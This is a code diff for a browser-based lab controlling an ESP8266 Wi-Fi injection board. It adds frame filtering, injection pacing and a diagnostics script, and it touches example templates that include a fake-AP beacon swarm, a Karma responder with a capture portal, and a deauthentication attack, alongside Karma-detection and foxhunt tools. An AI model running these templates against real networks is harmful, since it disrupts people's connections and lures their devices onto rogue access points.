@@ -2,7 +2,7 @@
 // Python (in the browser) builds 802.11 frames with the same pure-python builder
 // as the CLI (motoko_frames.py) and drives the board over SLIP through the bridge.
 
-import { WebSerialConnection, MockSerialConnection, T_INJECT, T_CH, T_RECV, T_DEBUG } from "./serial.js";
+import { WebSerialConnection, MockSerialConnection, T_INJECT, T_CH, T_FILTER, T_RECV, T_DEBUG } from "./serial.js";
 import { flashFirmware } from "./flasher.js";
 
 const PYODIDE_VERSION = "314.0.3";
@@ -12,7 +12,7 @@ const MONACO_BASE_URL = `https://cdn.jsdelivr.net/npm/monaco-editor@${MONACO_VER
 const HOME = "/home/pyodide";
 
 // Async dev methods the auto-await pass must know about (keep in sync with the shim).
-const DEVICE_METHODS = ["connect", "disconnect", "handshake", "set_channel", "inject",
+const DEVICE_METHODS = ["connect", "disconnect", "handshake", "set_channel", "filter", "inject",
   "inject_burst", "recv", "debug", "sleep", "scan", "run_template", "prompt", "qr"];
 
 const STARTER_SCRIPT = `# Motoko Python Lab — click Connect, then Run.  (Add ?demo=1 for a simulated board.)
@@ -49,6 +49,9 @@ class Device:
         return _loads(await device_js.handshake())
     async def set_channel(self, ch):
         await device_js.set_channel(int(ch))
+    async def filter(self, mask=0x05):
+        # bitmask: 0x01 mgmt, 0x02 ctrl, 0x04 data (default 0x05 = mgmt+data)
+        await device_js.filter(int(mask))
     async def inject(self, frame):
         await device_js.inject(frame if isinstance(frame, str) else motoko.hexstr(frame))
     async def inject_burst(self, frame, count=1, interval=0.0, burst=1):
@@ -116,6 +119,17 @@ const generatedFiles = new Map();
 // -------------------------------------------------------------------------- bridge
 function hexToBytes(h) { const o = new Uint8Array(h.length >> 1); for (let i = 0; i < o.length; i++) o[i] = parseInt(h.substr(i * 2, 2), 16); return o; }
 
+// The firmware blocks ~1ms (delay(1)) inside every inject while it hands the frame
+// to the radio, and the ESP8266's hardware UART RX FIFO is only ~128 bytes (~one
+// frame at 1 Mbaud). If the host streams frames back-to-back the FIFO overflows:
+// most injected frames are silently dropped (a 64-SSID beacon swarm shows up as
+// 1-2 networks), and a byte lost mid-frame can be misdecoded as a FILTER_SET
+// command with a garbage mask -- which quietly turns off management-frame RX until
+// the board is reset. Pacing each frame just under the firmware's drain rate keeps
+// the FIFO from ever filling. Measured-safe default; tunable via ?pace=N.
+const INJECT_PACE_MS = Math.max(0, Number(new URLSearchParams(location.search).get("pace")) || 2);
+async function pacedInject(bytes) { await serial.sendFrame(T_INJECT, bytes); if (INJECT_PACE_MS) await sleep(INJECT_PACE_MS); }
+
 function createBridge() {
   return {
     connect: async () => { await ensureConnected(); return true; },
@@ -134,13 +148,14 @@ function createBridge() {
       return JSON.stringify({ version: null, banner: debugLines.at(-1) || "" });
     },
     set_channel: async (ch) => { throwIfStopped(); await ensureConnected(); await serial.sendFrame(T_CH, [Number(ch) & 0xff]); },
-    inject: async (hex) => { throwIfStopped(); await ensureConnected(); await serial.sendFrame(T_INJECT, hexToBytes(String(hex))); },
+    filter: async (mask) => { throwIfStopped(); await ensureConnected(); await serial.sendFrame(T_FILTER, [Number(mask) & 0xff]); },
+    inject: async (hex) => { throwIfStopped(); await ensureConnected(); await pacedInject(hexToBytes(String(hex))); },
     inject_burst: async (hex, count, interval, burst) => {
       await ensureConnected();
       const bytes = hexToBytes(String(hex)); let sent = 0;
       for (let i = 0; i < count; i += 1) {
         throwIfStopped();
-        for (let k = 0; k < Math.max(1, burst); k += 1) { await serial.sendFrame(T_INJECT, bytes); sent += 1; }
+        for (let k = 0; k < Math.max(1, burst); k += 1) { await pacedInject(bytes); sent += 1; }
         if (interval) await sleep(interval * 1000);
       }
       return sent;
@@ -344,6 +359,34 @@ serial.addEventListener("error", (event) => writeConsole(`[serial error: ${event
 // -------------------------------------------------------------------------- templates / examples
 const EXAMPLES = {
   "Starter": STARTER_SCRIPT,
+  "Diagnostics (is my board OK?)": `# Run this first if scans come back empty. It RESETS the board (which cures a
+# receiver that a prior beacon swarm / heavy inject left wedged), reports the
+# firmware version, then listens on 1/6/11 and prints what it actually hears.
+from device import dev
+import motoko
+dev.connect()
+hs = dev.handshake()                               # reset + read boot banner
+print("firmware:", hs.get('banner', '?'), "(v%s)" % hs.get('version', '?'))
+dev.filter(0x01 | 0x04)                            # mgmt (beacons/probes) + data
+CHANNELS = [1, 6, 11]
+DWELL_MS = 1500
+total = 0
+for ch in CHANNELS:
+    dev.set_channel(ch)
+    frames = dev.recv(DWELL_MS)
+    ps = [motoko.parse(f['hex']) for f in frames]
+    mgmt = sum(1 for p in ps if p.get('type') == 0)
+    data = sum(1 for p in ps if p.get('type') == 2)
+    aps  = len({p.get('addr3') for p in ps if p.get('subtype') in (8, 5)})
+    total += len(frames)
+    print(f"  ch{ch:>2}: {len(frames):4} frames ({mgmt} mgmt, {data} data), ~{aps} APs")
+print("")
+if total == 0:
+    print("NO FRAMES HEARD. If you're on real hardware: check the antenna + USB cable,")
+    print("try a different channel, or reflash. (In demo mode a low count is normal.)")
+else:
+    print(f"HEALTHY: {total} frames received across {CHANNELS}. RX is working.")
+`,
   "Scan / recon": `from device import dev
 CHANNELS = [1, 6, 11]
 DWELL_MS = 1500                          # time spent listening on EACH channel
@@ -375,17 +418,23 @@ SSIDS = [
     "USC Guest Wireless", "WHOPPERWIFI", "WK-Guest", "WL-GUEST", "WLAN-GUEST",
     "Wendys_Guest", "WlanVPN", "admin-guest", "att-wifi", "attwifi",
 ]
-dev.connect(); dev.set_channel(6)
+dev.connect(); dev.handshake()                       # reset -> clean board state (see note below)
+dev.set_channel(6)
 bssid = lambda i: "02:00:ca:fe:00:%02x" % i          # fake-AP MAC per SSID (edit the scheme freely)
 frames = [motoko.beacon(s, bssid(i), channel=6) for i, s in enumerate(SSIDS)]
 bssid2ssid = {bssid(i): s for i, s in enumerate(SSIDS)}
+# dev.inject() is auto-paced (~2 ms/frame). Injecting all 64 back-to-back with NO
+# pacing overruns the ESP8266's TX queue -> most beacons never leave the radio (your
+# phone sees 1-2), AND it wedges the board's receiver until reset. Pacing fixes both:
+# on the bench ~26-39 of the 64 SSIDs show up in any one phone scan. Keep the listen
+# window short so beaconing stays near-continuous between scans.
 print(f"Swarming {len(SSIDS)} SSIDs on ch6 + watching for clients. Stop to end.")
 print("(demo mode fakes one client joining; a real board prints actual clients)")
 seen = set()
 while True:
     for f in frames:
         dev.inject(f)
-    for fr in dev.recv(400):                         # listen for join attempts to our fake APs
+    for fr in dev.recv(120):                         # brief listen for join attempts to our fake APs
         p = motoko.parse(fr['hex'])
         if p.get('subtype') in (0, 2, 11) and p.get('addr1') in bssid2ssid:
             key = (p['addr2'], p['addr1'])
@@ -398,7 +447,9 @@ while True:
 # site/portals/birthday.html. The radio pipe does the karma responses + capture.
 from device import dev
 import motoko
-dev.connect(); dev.set_channel(6)
+dev.connect(); dev.handshake()          # reset first: a prior swarm can leave RX wedged
+dev.set_channel(6)
+dev.filter(0x01 | 0x04)                  # receive mgmt (probes) + data
 BSSID = "02:00:c0:ff:ee:0a"
 print("Karma active — answering directed probes + logging clients. Stop to end.")
 seen = set()
@@ -420,7 +471,8 @@ import motoko
 FAKES   = ["Pineapple%d" % i for i in range(1, 35)]   # 34 names no real AP should host
 SRC     = "02:00:de:ad:be:01"                          # MAC our probe requests are sent from
 CHANNEL = 6
-dev.connect(); dev.set_channel(CHANNEL)
+dev.connect(); dev.handshake()                          # reset first for clean RX
+dev.set_channel(CHANNEL)
 fakes = set(FAKES)
 print(f"Probing {len(FAKES)} non-existent SSIDs on ch{CHANNEL}. Anything that answers is a Karma/Pineapple AP. Stop to end.")
 suspects = {}
@@ -441,7 +493,8 @@ from device import dev
 import motoko
 TARGET = "aa:bb:cc:dd:ee:ff"   # <- set to a BSSID/MAC from a scan
 CHANNEL = 6
-dev.connect(); dev.set_channel(CHANNEL)
+dev.connect(); dev.handshake()                 # reset first for clean RX
+dev.set_channel(CHANNEL)
 print(f"Foxhunting {TARGET} on ch{CHANNEL}. Stop to end.")
 while True:
     best = None
@@ -488,7 +541,8 @@ from device import dev
 import motoko
 CHANNELS = [1, 6, 11]
 DWELL_MS = 2500                                    # listen per channel
-dev.connect()
+dev.connect(); dev.handshake()                    # reset first: a prior swarm/inject can leave RX wedged
+dev.filter(0x01 | 0x04)                           # receive mgmt (beacons/probes) + data
 aps = {}       # bssid -> ssid
 clients = {}   # mac  -> {"bssid": set(), "probes": set()}
 print(f"Hunting on {CHANNELS}, {DWELL_MS} ms each ...")
@@ -530,6 +584,8 @@ CHANNELS  = [1, 6, 11]
 DWELL_MS  = 1500                                                      # per channel
 SRC       = "02:00:de:ad:be:02"                                       # MAC our probes come from
 want = set(ORG_SSIDS)
+dev.connect(); dev.handshake()                                        # reset first for clean RX
+dev.filter(0x01 | 0x04)                                               # mgmt (beacons/probe-resp) + data
 print(f"Watching for {len(ORG_SSIDS)} org SSIDs across {CHANNELS}. Stop to end.")
 seen = set()
 while True:
@@ -553,7 +609,8 @@ SSID = "FreeAirportWiFi"; PASSWORD = "hunter2"; SEC = "WPA"; HIDDEN = True
 s = motoko.wifi_qr_string(SSID, PASSWORD, SEC, HIDDEN)
 print("Wi-Fi string:", s)
 print(dev.qr(s))                         # scannable ASCII QR (offline)
-dev.connect(); dev.set_channel(6)
+dev.connect(); dev.handshake()           # reset first for clean RX
+dev.set_channel(6)
 print(f"Watching for anyone probing '{SSID}' on ch6. Stop to end.")
 seen = set()
 while True:
@@ -565,7 +622,8 @@ while True:
   "Deauth (authorized)": `# Authorized RF only. Knocks a client off its AP.
 from device import dev
 import motoko
-dev.connect(); dev.set_channel(6)
+dev.connect(); dev.handshake()   # reset for clean state
+dev.set_channel(6)
 AP = "00:c0:ca:8f:d8:7e"      # target BSSID
 VICTIM = "ff:ff:ff:ff:ff:ff"  # broadcast, or a specific client MAC
 f = motoko.deauth(VICTIM, AP, reason=7)
